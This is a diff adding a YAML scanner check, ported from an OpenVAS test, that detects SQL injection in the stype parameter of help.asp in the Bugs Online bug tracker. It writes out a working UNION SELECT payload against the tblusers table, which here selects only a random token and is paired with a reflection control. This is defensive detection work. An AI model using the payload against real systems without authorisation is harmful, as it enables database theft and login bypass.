@@ -1,0 +1,120 @@
+# Bugs Online <= 2.14 — SQL injection in help.asp (stype parameter)
+#
+# The ASP bug tracker Bugs Online passes the stype parameter of help.asp into a SQL query without escaping,
+# so a UNION SELECT from the tblusers table returns attacker-chosen values in the help page. No CVE is assigned.
+#
+# Detection (QoD 75): help.asp must answer 200 (the gate), then
+#   help.asp?stype=-999' union select 1,2,'<token>' from tblusers where '1
+# must return the random token. A control request that only carries the token in stype (no UNION) must NOT
+# return it, which rules out pages that echo the parameter. Only a random marker is selected; no user data
+# is read.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_bugs_online_sqli_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: a reflection control, and the marker is a random token instead of a fixed string
+# that can appear on the page by chance.
+uid: 9c0e5d7a-3b82-4e1f-8a64-52f1d6b0c7e3
+name: "Bugs Online help.asp stype parameter SQL injection"
+description: |
+  Detects the SQL injection in the stype parameter of help.asp in Bugs Online 2.14 and earlier.
+
+  The test requests help.asp, then sends a UNION SELECT from the tblusers table that selects a random token
+  as its third column and reports the finding when the token comes back in the page. A control request that
+  puts the token in stype without the UNION must not return it, which rules out pages that echo the
+  parameter. Only the random token is selected; no stored data is read.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [bugs-online, asp, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/34388"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(6);
+      #{ tok: t,
+         inj: "-999'%20union%20select%201,2,'" + t + "'%20from%20tblusers%20where%20'1",
+         ctl: t }
+    store_as: q
+
+  - id: init-base
+    action: set_var
+    var_name: base
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/bugs", "/bugsonline", "/bugs_online", "/BugsOnline"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: baseline
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/help.asp"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: base
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/help.asp?stype={{q.inj}}"
+    condition: "base.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: inj
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/help.asp?stype={{q.ctl}}"
+    condition: 'inj.status == 200 && type_of(inj.body) == "string" && stridx(inj.body, q.tok) >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'base.status == 200 && inj.status == 200 && ctl.status > 0 && type_of(base.body) == "string" && type_of(inj.body) == "string" && type_of(ctl.body) == "string"'
+    code: |
+      #{ ok: stridx(inj.body, q.tok) >= 0 && stridx(ctl.body, q.tok) < 0 && stridx(base.body, q.tok) < 0 }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Bugs Online help.asp stype parameter SQL injection"
+        description: "A UNION SELECT placed in the stype parameter of help.asp returned the random token it selected, while the same token sent without the UNION was not echoed: the parameter is inserted into a SQL query without escaping, so an attacker can read the database (including the tblusers table) and bypass the login."
+        remediation: "Bugs Online is no longer maintained; remove it or restrict access to a trusted network, and validate the stype parameter if the code is kept."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/help.asp?stype=-999' union select 1,2,'<token>' from tblusers where '1 returned the token on port {{port}}; the token without the UNION was not echoed"
+      stop: true
